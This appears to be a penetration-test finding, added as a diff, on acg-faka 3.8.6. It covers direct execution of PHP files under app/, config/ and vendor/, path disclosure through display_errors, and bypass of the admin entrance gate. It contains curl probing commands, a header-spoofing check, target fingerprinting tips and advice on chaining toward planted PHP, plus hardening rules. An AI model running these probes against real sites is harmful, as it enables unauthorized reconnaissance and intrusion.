@@ -1,0 +1,182 @@
+# acg-faka：app/ · config/ · vendor/ 下 .php 匿名直执行 + display_errors 路径泄露 + 闸门旁路原语
+
+## 一、根因
+
+acg-faka 是原生 PHP8 项目，目录结构为：
+
+```
+/index.php          ← 唯一合法入口（Kernel → AdminEntrance → 插件 Entrance 闸门）
+/app/               ← 控制器、模型、插件、模板
+/config/            ← database.php / app.php / dependencies.php
+/kernel/            ← 框架内核
+/vendor/            ← composer 依赖
+/public/ 或 仓库根   ← webroot
+```
+
+部署时 webroot 被指到**仓库根**，且 nginx 没有套官方 `docker/nginx.conf` 里对
+`/app/ /config/ /kernel/ /runtime/ /vendor/` 的拦截规则。结果是：
+
+- `*.php` → 交给 php-fpm 执行（不是源码下载）
+- 非 php 静态件 → 按 nginx 规则处理（本实例 vendor 下的 .json 不可读，/app 下 .js 可读）
+- 目录本身 → `app/` 返回 nginx 403（autoindex off），`config/`、`vendor/` 返回站点软 404
+
+被直执行的 .php **没有 index.php 的引导上下文**：没有 autoload、没有 Kernel、没有
+AdminEntrance 闸门、没有 Session 初始化。于是：
+
+| 文件内容形态 | 直读结果 |
+|---|---|
+| `return [...]`（配置文件） | HTTP 200，0 字节，`text/html; charset=UTF-8` |
+| 只 `declare` 一个独立 class/interface | HTTP 200，0 字节 |
+| `class X extends/implements <框架类>` | HTTP 200，未捕获 Error + 物理路径 + 行号 |
+| 有顶层可执行代码 | 200 + 其输出（理论上） |
+
+因为 `display_errors=On`，第二类会把
+`/www/wwwroot/<site>/...` 完整路径与 Stack trace 打到页面上。
+
+## 二、复现步骤（零凭据）
+
+```bash
+T=https://TARGET
+UA='Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 Chrome/120.0 Safari/537.36'
+
+# 0) 软 404 基线（判否时必须先取）
+curl -sk --noproxy '*' -A "$UA" -o /dev/null -w '%{http_code} %{size_download}\n' \
+  "$T/app/Plugin/__nope__/Config/Info.php"
+# 本实例：404 13581
+
+# 1) app/ 下错误页 → 绝对路径
+curl -sk --noproxy '*' -A "$UA" "$T/app/Plugin/Entrance/Config/Info.php"
+curl -sk --noproxy '*' -A "$UA" "$T/app/Plugin/Entrance/Hook/Main.php"
+curl -sk --noproxy '*' -A "$UA" "$T/app/Controller/User/Order.php"
+curl -sk --noproxy '*' -A "$UA" "$T/app/Controller/Base/API/User.php"
+
+# 2) config/ 下配置被 PHP 执行（0 字节 = 执行成功且无输出）
+for f in database.php app.php dependencies.php; do
+  curl -sk --noproxy '*' -A "$UA" -o /dev/null -w "$f %{http_code} %{size_download}\n" "$T/config/$f"
+done
+
+# 3) vendor/ 裸执行（0 字节）+ 依赖类缺失错误页（路径泄露）
+curl -sk --noproxy '*' -A "$UA" -o /dev/null -w 'autoload %{http_code} %{size_download}\n' "$T/vendor/autoload.php"
+curl -sk --noproxy '*' -A "$UA" "$T/vendor/guzzlehttp/guzzle/src/Client.php"
+curl -sk --noproxy '*' -A "$UA" "$T/vendor/illuminate/database/Capsule/Manager.php"
+
+# 4) PATH_INFO 同样命中（证明是按脚本执行，不是按完整文件路径匹配）
+curl -sk --noproxy '*' -A "$UA" "$T/app/Plugin/Entrance/Config/Info.php/x"
+
+# 5) 闸门对照（必须做，用来证明直读通道绕过了闸门）
+curl -sk --noproxy '*' -A "$UA" -D- -o /dev/null "$T/admin"          # 302 -> /admin/authentication/login
+curl -sk --noproxy '*' -A "$UA" "$T/admin/api/index"                 # 「没有使用正确入口访问后台」
+curl -sk --noproxy '*' -A "$UA" -H 'X-Forwarded-For: 127.0.0.1' "$T/admin/api/index"  # 仍拦截
+```
+
+## 三、判据
+
+**A. 路径泄露 / 文件执行（必须同时满足）**
+
+| # | 判据 |
+|---|---|
+| a | HTTP 200 且 `Content-Type: text/html; charset=UTF-8`（php-fpm 默认 mimetype；静态源码下载通常不是这个） |
+| b | 正文含 `Fatal error` / `Uncaught Error`，并含确切物理路径 + `:<line>` |
+| c | 字节数与软 404 基线明显不同（本实例软 404=13581B，错误页 200~320B） |
+
+**B. 「0 字节 = 执行成功」判据**
+
+- 200 + `size_download=0` + `Content-Type: text/html; charset=UTF-8`
+- 反证：若为静态文件下载，会返回源码、size > 0；若被 nginx deny 是 403；若文件不存在是软 404。
+- 但**0 字节本身不能区分「文件不存在但返回 200」**——本实例不存在返回 404/13581，故 200/0 可判存在。
+
+**C. 闸门旁路判据**
+
+1. `/admin` 或 `/admin/api/*` 返回安全校验页（或 302 到登录）；
+2. 同一时间 `app/ config/ vendor/` 下 .php 返回 200 并执行；
+3. 则该执行路径不经过 index.php，与闸门是两条互不影响的通道。
+
+**D. 目录/响应三分法（本实例基线）**
+
+| 响应 | 含义 |
+|---|---|
+| 403 / 548B `text/html`，`server: nginx` | nginx 原生拒绝（autoindex off / deny） |
+| 404 / 13581B | 站点软 404（应用接管，路由不存在） |
+| 200 / 0B | 目标 .php 真实存在且被执行 |
+| 200 / 200~320B | 目标 .php 被执行且抛错 → 路径泄露 |
+
+## 四、实测数据（acg-faka 3.8.6 / nginx / 源站直连）
+
+```
+/app/Plugin/Entrance/Config/Info.php     200  280  Fatal error ... /www/wwwroot/<site>/app/Plugin/Entrance/Config/Info.php:7
+/app/Plugin/Entrance/Hook/Main.php       200  298  Class "App\Controller\Base\View\ManagePlugin" not found ...:15
+/app/Controller/User/Order.php           200  282  Class "App\Controller\Base\View\User" not found ...:14
+/app/Controller/Base/API/User.php        200  283  同构
+/config/database.php                     200  0
+/config/app.php                          200  0
+/config/dependencies.php                 200  0
+/vendor/autoload.php                     200  0
+/vendor/composer/autoload_real.php       200  0
+/vendor/composer/autoload_static.php     200  0
+/vendor/composer/autoload_classmap.php   200  0
+/vendor/composer/autoload_psr4.php       200  0
+/vendor/composer/autoload_namespaces.php 200  0
+/vendor/composer/autoload_files.php      200  0
+/vendor/composer/installed.php           200  0
+/vendor/composer/InstalledVersions.php   200  0
+/vendor/composer/ClassLoader.php         200  0
+/vendor/guzzlehttp/guzzle/src/Client.php 200  303  Interface "GuzzleHttp\ClientInterface" not found ...:17
+/vendor/illuminate/database/Capsule/Manager.php 200 207 同构
+/app/Plugin/Entrance/Config/Info.php/x   200  280  PATH_INFO 不影响
+/config/database.php/x                   200  0
+/app/  /app/Controller/  /app/Plugin/    403  548  nginx
+/config/  /vendor/                       404  13581 软 404
+/vendor/*/composer.json, installed.json  404  13581 拿不到依赖版本
+/composer.json /composer.lock /.env /.git/HEAD 404 13581
+/admin                                   302  Location: /admin/authentication/login
+/admin/api/index                         200  1380 「没有使用正确入口访问后台」+ Request ID + 访问者 IP
+/admin/api/index + XFF 127.0.0.1         200  1283 仍拦截
+/plugin/ThreadManager/admin/command      200  13544 「当前插件未启用」
+```
+
+## 五、危害边界（写报告别越界）
+
+- **能拿到**：服务器绝对路径、目录结构与文件名、控制器/插件/依赖是否安装（存在性预言机）。
+- **拿不到**：
+  - `config/database.php` 是 `return [...]`，执行后 0 字节 → DB 口令读不到；
+  - `vendor/composer/installed.json`、`vendor/*/composer.json` 返回软 404 → 依赖版本清单读不到；
+  - `/vendor/` 下非 php 静态件整体不可直读；
+  - `app/Plugin/<Name>/Config/Config.php` 200/0B → 只能证明文件存在。
+  - 备份/临时后缀（`.bak/.swp/.old/.orig/.php~`）一律软 404。
+- **真正的价值是「前置原语」**：直读通道独立于 index.php 的 Kernel/AdminEntrance/Entrance 闸门。
+  只要后续能拿到任一可写 `app/`（或 `public/`）的落点——插件安装、补丁、上传、模板写、
+  日志包含——就可以把 PHP 落到 `app/` 下，浏览器/curl 直接请求即执行，**完全不需要安全入口地址**。
+
+## 六、失败排查（常见原因）
+
+| 现象 | 原因 |
+|---|---|
+| 所有路径都是 13581B 软 404 | docroot 指向 `public/`，仓库根不在 webroot → 本条不适用 |
+| 所有 .php 都是 403/548B | nginx 已按官方 conf 对 app/config/kernel/vendor 做 deny |
+| 200 但正文是源码 | nginx 没有把 .php 交给 php-fpm（缺 fastcgi 配置），那是源码泄露而非执行 |
+| 200 且 0 字节 | display_errors=Off 或无错误 → 只有「文件存在」信号，仍可用于枚举 |
+| 请求目录返回 200 且列目录 | autoindex on，属于另一类问题，先跑目录列举更省事 |
+| 目标不是 acg-faka | 先做指纹：`/assets/*?v=3.8.6`、`/assets/common/js/csp-bind.js?v=3.8.6.<ts>`、Cookie `ACG_CSP`/`ACG-SHOP`、`/user/api/<Ctrl>/<action>` 驼峰路由、后台拦截页 |
+
+## 七、与既有条目的关系
+
+- 同靶标 id 595：覆盖 `app/Plugin/<Name>/Config/Info.php` 路径泄露 + 插件清单预言机 + `Submit.js` 直读。
+  **本条目新增**：`app/Controller/**`、`config/**`、`vendor/**` 三个目录的验证矩阵（含 0 字节判据）、
+  PATH_INFO 命中、以及「该通道不经过 index.php 闸门」的正式判定。
+- 同靶标 id 597：`app/View/**/*.html` Smarty 模板静态直出，是同一条加固缺失的另一个面。
+
+## 八、加固
+
+```nginx
+location ^~ /app/     { deny all; }
+location ^~ /config/  { deny all; }
+location ^~ /kernel/  { deny all; }
+location ^~ /vendor/  { deny all; }
+location ^~ /runtime/ { deny all; }
+# 仅保留真正需要对外的最小静态目录（/assets/、/favicon.ico）
+```
+```ini
+display_errors = Off
+log_errors = On
+```
+另外把 webroot 指到 `public/`（若有），或给 `.php` 加 `location ~ \.php$ { ... }` 精确匹配。
